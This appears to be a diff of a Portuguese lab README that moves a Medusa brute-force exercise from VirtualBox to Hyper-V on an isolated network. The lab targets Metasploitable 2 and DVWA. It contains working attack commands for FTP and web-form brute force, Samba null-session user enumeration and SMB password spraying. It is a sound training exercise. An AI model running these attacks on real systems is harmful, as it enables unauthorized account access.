@@ -42,31 +42,53 @@ Simulação controlada de ataques de força bruta contra FTP, formulário web (D
 
 | Item | Detalhe |
 |---|---|
-| Virtualização | Oracle VirtualBox |
-| Atacante | Kali Linux — `192.168.56.XXX` |
-| Alvo | Metasploitable 2 — `192.168.56.XXX` (inclui o DVWA em `/dvwa`) |
-| Rede | Host-only (`vboxnet0`, `192.168.56.0/24`), sem acesso à internet |
+| Virtualização | Microsoft Hyper-V (Windows) |
+| Atacante | Kali Linux — `192.168.56.10` |
+| Alvo | Metasploitable 2 — `192.168.56.101` (inclui o DVWA em `/dvwa`) |
+| Rede | Switch virtual **interno** `LabMedusa` (`192.168.56.0/24`), sem acesso à internet |
 | Ferramentas | Medusa, Nmap, enum4linux, smbclient, cliente ftp, navegador |
 
 ### Sobre a rede
 
-O enunciado fala em "rede interna (host-only)", mas no VirtualBox esses são **dois modos diferentes**:
+O enunciado fala em VirtualBox com "rede interna (host-only)". No Hyper-V os equivalentes são os tipos de switch virtual:
 
-| Modo | Quem se enxerga | Uso aqui |
-|---|---|---|
-| **Host-only** | As VMs entre si **e** o computador hospedeiro | ✅ Escolhido: permite acessar o DVWA pelo navegador do host e copiar evidências |
-| **Rede interna** | Só as VMs entre si | Mais isolado, também serve |
-| NAT / Bridge | Saída para a internet / rede da casa | ❌ Nunca para o Metasploitable: ele é vulnerável de propósito |
+| Switch do Hyper-V | Equivale no VirtualBox a | Quem se enxerga | Uso aqui |
+|---|---|---|---|
+| **Interno** | Host-only | As VMs entre si **e** o Windows hospedeiro | ✅ Escolhido: permite abrir o DVWA pelo navegador do host |
+| **Privado** | Rede interna | Só as VMs entre si | Mais isolado, também serve |
+| Externo / Default Switch | Bridge / NAT | Rede da casa / internet | ❌ Nunca para o Metasploitable: ele é vulnerável de propósito |
+
+O switch interno **não tem DHCP**, por isso os IPs foram configurados à mão.
 
 ### Passo a passo
 
-1. Importar o Metasploitable 2 (`.vmdk`) e o Kali no VirtualBox.
-2. Em **Arquivo → Ferramentas → Gerenciador de Rede**, confirmar a rede host-only `vboxnet0`.
-3. Em cada VM: **Configurações → Rede → Adaptador 1 → Placa de rede exclusiva de hospedeiro (host-only)**.
-4. Ligar as VMs. Metasploitable: login `msfadmin` / `msfadmin`, depois `ifconfig` para ver o IP.
-5. No Kali: `ip a` e `ping <IP_DO_ALVO>`.
+1. **Criar o switch** (PowerShell como administrador):
 
-📸 *Prints: `images/01-rede-virtualbox.png`, `images/02-ips.png`*
+   ```powershell
+   New-VMSwitch -Name "LabMedusa" -SwitchType Internal
+   New-NetIPAddress -InterfaceAlias "vEthernet (LabMedusa)" -IPAddress 192.168.56.1 -PrefixLength 24
+   ```
+
+2. **Kali:** usar a imagem pronta para Hyper-V do site oficial do Kali (ou instalar pela ISO), conectar a placa de rede ao switch `LabMedusa` e definir o IP fixo `192.168.56.10/24` (ex.: `sudo nmcli con mod "Wired connection 1" ipv4.method manual ipv4.addresses 192.168.56.10/24` e reconectar).
+
+3. **Metasploitable 2:** ele vem como `.vmdk` (formato VMware/VirtualBox), e o Hyper-V usa `.vhd`/`.vhdx`.
+   - Converter o disco, por exemplo com `qemu-img convert -O vhdx Metasploitable.vmdk Metasploitable.vhdx` ou com o StarWind V2V Converter.
+   - Criar a VM como **Geração 1** (o sistema é antigo e não dá boot em UEFI) apontando para o disco convertido.
+   - **Remover o "Adaptador de rede" padrão e adicionar um "Adaptador de rede herdado" (Legacy Network Adapter)** ligado ao `LabMedusa`. O kernel do Metasploitable 2 (Ubuntu 8.04) não tem driver para a placa sintética do Hyper-V; sem a herdada, a VM liga sem rede.
+   - Dentro da VM (login `msfadmin` / `msfadmin`), fixar o IP em `/etc/network/interfaces`:
+
+     ```
+     auto eth0
+     iface eth0 inet static
+         address 192.168.56.101
+         netmask 255.255.255.0
+     ```
+
+     e aplicar com `sudo /etc/init.d/networking restart`.
+
+4. **Teste:** no Kali, `ping 192.168.56.101`. No Windows, abrir `http://192.168.56.101/dvwa`.
+
+📸 *Prints: `images/01-rede-hyperv.png`, `images/02-ips.png`*
 
 ---
 
@@ -98,7 +120,7 @@ O enunciado fala em "rede interna (host-only)", mas no VirtualBox esses são **d
 
 ```bash
 chmod +x scripts/*.sh
-./scripts/01_recon.sh 192.168.56.XXX
+./scripts/01_recon.sh 192.168.56.101
 ```
 
 Cada script mostra a saída na tela e grava uma cópia com data e comando em `evidencias/`.
@@ -108,7 +130,7 @@ Cada script mostra a saída na tela e grava uma cópia com data e comando em `ev
 ## 1. Reconhecimento
 
 ```bash
-nmap -sV -p 21,22,80,139,445 192.168.56.XXX
+nmap -sV -p 21,22,80,139,445 192.168.56.101
 ```
 
 **Saída obtida:**
@@ -128,7 +150,7 @@ nmap -sV -p 21,22,80,139,445 192.168.56.XXX
 FTP transmite usuário e senha em texto claro e, por padrão, não limita tentativas. É o alvo clássico para força bruta.
 
 ```bash
-medusa -h 192.168.56.XXX -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp -t 6 -e ns -f
+medusa -h 192.168.56.101 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp -t 6 -e ns -f
 ```
 
 | Opção | Função |
@@ -149,7 +171,7 @@ medusa -h 192.168.56.XXX -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ft
 **Validação do acesso:**
 
 ```bash
-ftp 192.168.56.XXX
+ftp 192.168.56.101
 # usuário e senha encontrados
 ftp> ls
 ftp> bye
@@ -167,7 +189,7 @@ ftp> bye
 
 ### 3.1 Entender o formulário antes de atacar
 
-No navegador, abra `http://192.168.56.XXX/dvwa/login.php`, pressione **F12 → Rede**, tente um login errado e observe a requisição:
+No navegador, abra `http://192.168.56.101/dvwa/login.php`, pressione **F12 → Rede**, tente um login errado e observe a requisição:
 
 - **Método:** `POST`
 - **Campos:** `username`, `password`, `Login=Login`
@@ -180,7 +202,7 @@ Essas três informações viram os parâmetros do Medusa.
 ### 3.2 Ataque
 
 ```bash
-medusa -h 192.168.56.XXX -U wordlists/usuarios-dvwa.txt -P wordlists/senhas-dvwa.txt \
+medusa -h 192.168.56.101 -U wordlists/usuarios-dvwa.txt -P wordlists/senhas-dvwa.txt \
   -M web-form \
   -m FORM:"dvwa/login.php" \
   -m FORM-DATA:"post?username=&password=&Login=Login" \
@@ -210,7 +232,7 @@ medusa -h 192.168.56.XXX -U wordlists/usuarios-dvwa.txt -P wordlists/senhas-dvwa
 Depois de logado, com **DVWA Security = low**, a página `vulnerabilities/brute/` recebe usuário e senha por **GET** e exige o cookie de sessão:
 
 ```bash
-./scripts/03b_dvwa_brute_page.sh 192.168.56.XXX <PHPSESSID>
+./scripts/03b_dvwa_brute_page.sh 192.168.56.101 <PHPSESSID>
 ```
 
 ---
@@ -222,7 +244,7 @@ Depois de logado, com **DVWA Security = low**, a página `vulnerabilities/brute/
 Password spraying só funciona se o atacante souber **quais usuários existem**. O Samba do Metasploitable 2 aceita *sessão nula* (conexão sem credenciais) e entrega a lista:
 
 ```bash
-enum4linux -U 192.168.56.XXX
+enum4linux -U 192.168.56.101
 ```
 
 ```text
@@ -236,7 +258,7 @@ enum4linux -U 192.168.56.XXX
 Em vez de testar muitas senhas contra uma conta (o que dispara bloqueio), testa-se **uma senha comum contra todas as contas**, com pausa entre as rodadas:
 
 ```bash
-medusa -h 192.168.56.XXX -U wordlists/usuarios.txt -p 'msfadmin' -M smbnt -t 1
+medusa -h 192.168.56.101 -U wordlists/usuarios.txt -p 'msfadmin' -M smbnt -t 1
 ```
 
 O script `04_smb_enum_spray.sh` repete isso para cada senha de `wordlists/spray.txt`, com 5 segundos de intervalo.
@@ -250,7 +272,7 @@ O script `04_smb_enum_spray.sh` repete isso para cada senha de `wordlists/spray.
 **Validação:**
 
 ```bash
-smbclient -L //192.168.56.XXX -U <usuário_encontrado>
+smbclient -L //192.168.56.101 -U <usuário_encontrado>
 ```
 
 ```text
